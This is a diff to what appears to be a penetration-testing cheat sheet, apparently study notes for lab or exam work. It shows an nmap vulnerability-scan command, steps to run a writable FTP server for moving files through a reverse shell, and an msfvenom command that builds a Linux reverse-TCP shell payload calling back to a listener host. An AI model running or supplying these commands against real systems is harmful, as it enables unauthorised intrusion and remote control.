@@ -22,7 +22,7 @@
 
 `nmap --script vuln target -p445`
 
-### *Directory Traversal
+### * Directory Traversal
 
 ***
 
@@ -119,7 +119,10 @@
 
 OR 
 
-###### In Kali
+###### Download a the FTP server 
+`pip install pyftpdlib`
+
+###### Running a FTP server
 `python -m pyftpdlib -p 21 -w`
 
 ###### In reverse shell
@@ -211,7 +214,7 @@ nano/vi the file and copy paste in.
 
 ##### Linux x86
 
-`msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.11.0.105 LPORT=443 EXITFUNC=process -f js_le`
+`msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.10.10.10 LPORT=443 EXITFUNC=process -f js_le`
 
 ### * Mail Servers
 ***
